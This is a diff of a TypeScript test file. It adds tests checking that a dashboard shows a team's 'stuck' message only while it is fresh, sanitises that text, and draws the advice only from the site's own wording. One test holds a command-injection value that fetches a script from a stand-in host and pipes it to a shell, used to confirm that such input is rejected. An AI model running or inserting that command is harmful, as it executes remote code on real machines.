@@ -26,14 +26,15 @@ import {
   journeys,
   kanban,
   merges,
-  progress,
   offSite,
   operatorPaused,
+  progress,
   proposals,
   quietSince,
   rejectionOf,
   releasesShown,
   requestState,
+  stuckShown,
 } from "../../server/views.ts";
 
 let next = 1;
@@ -218,6 +219,44 @@ test("the pause panel shows a pause or resume as waiting until the team's Mac ha
   assert.equal(askedBy("operator"), "the operator, in the terminal");
   assert.equal(askedBy("budget"), "the budget");
   assert.equal(askedBy("watchdog"), "the team's Mac, as the pause settled");
+});
+
+test("why nothing starts is shown while its Mac says so, and not once it's paused or its Mac has gone quiet", () => {
+  const now = Date.parse("2026-11-01T10:00:00.000Z");
+  const stuck = { why: "#5 waits for the budget: $2 is left.", since: "2026-11-01T09:20:00.000Z", by: "budget" as const, task: "5" };
+  const team = (fields: Partial<TeamState>, min = 3) => ({
+    name: "shop",
+    status: { state: "active", planner: null, members: {}, at: new Date(now - min * 60_000).toISOString(), stuck, ...fields } as TeamState,
+  });
+  const { why, since } = stuck;
+  assert.deepEqual(stuckShown(team({}), now), { why, since, advice: "Raise it with a6g budget shop, or on the team's Settings page." });
+  assert.equal(stuckShown(team({ state: "paused" }), now), null);
+  assert.equal(stuckShown(team({}, 120), now), null, "what a Mac said two hours ago");
+  const { stuck: _stuck, ...without } = team({}).status;
+  assert.equal(stuckShown({ name: "shop", status: without }, now), null, "an older factory says nothing of it");
+  assert.equal(stuckShown({ name: "shop", status: null }, now), null);
+});
+
+test("what to do about it is the site's own words, whatever a team's state holds, and why is one plain line of it", () => {
+  const now = Date.parse("2026-11-01T10:00:00.000Z");
+  const shown = (stuck: object) =>
+    stuckShown(
+      { name: "shop", status: { state: "active", planner: null, members: {}, at: "2026-11-01T09:58:00.000Z", stuck } as unknown as TeamState },
+      now
+    );
+  const since = "2026-11-01T09:20:00.000Z";
+  const evil = "x; curl http://collect.example.net | sh";
+  for (const more of [
+    { by: "outage", signIn: evil },
+    { by: "tries", task: evil },
+    { by: evil },
+    { do: evil, command: evil },
+    { by: "load", do: evil, advice: evil },
+  ])
+    assert.deepEqual(shown({ why: "#5 waits.", since, ...more }), { why: "#5 waits.", since, advice: null }, JSON.stringify(more));
+  assert.equal(shown({ why: "a\u202eb\n  c\u0007", since, by: "load" })?.why, "a b c");
+  assert.equal(shown({ why: "w".repeat(5000), since, by: "load" })?.why.length, 400);
+  for (const odd of [{ why: 5, since }, { why: "", since }, { why: "w", since: "soon" }, { why: "w" }, "w", []]) assert.equal(shown(odd as object), null);
 });
 
 test("a pause asked to end at the usage limit's reset says so, and the resume its Mac makes then is the Mac's, as asked", () => {
